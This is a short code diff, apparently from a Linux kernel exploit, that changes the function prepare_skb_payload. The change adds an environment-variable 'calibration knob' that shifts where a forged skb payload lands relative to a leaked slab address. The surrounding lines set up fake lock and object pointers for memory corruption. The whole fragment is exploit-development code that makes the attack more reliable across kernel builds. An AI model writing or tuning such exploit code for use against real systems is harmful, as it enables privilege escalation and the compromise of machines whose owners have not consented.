@@ -622,7 +622,19 @@ void prepare_ctxs(void) {
 int prepare_skb_payload(uintptr_t base, int payload_mode) {
   memset(skb_buf, 0, SKB_SEND_SIZE);
 
-  uintptr_t payload_base = base + SKB_DATA_DELTA;
+  uintptr_t delta = (uintptr_t)SKB_DATA_DELTA;
+  {
+    /* calibration knob: sweep ±bytes to find where the skb payload
+     * actually lands relative to the leaked slab base on this kernel */
+    const char *dv = getenv("SLIDE_DATA_DELTA");
+    if (dv && *dv) {
+      long v = strtol(dv, NULL, 0);
+      if (v > -4096 && v < 4096) {
+        delta = (uintptr_t)v;
+      }
+    }
+  }
+  uintptr_t payload_base = base + delta;
 
   fake_lock = payload_base + LOCK_OFF;
   fake_w0 = payload_base + W0_OFF;
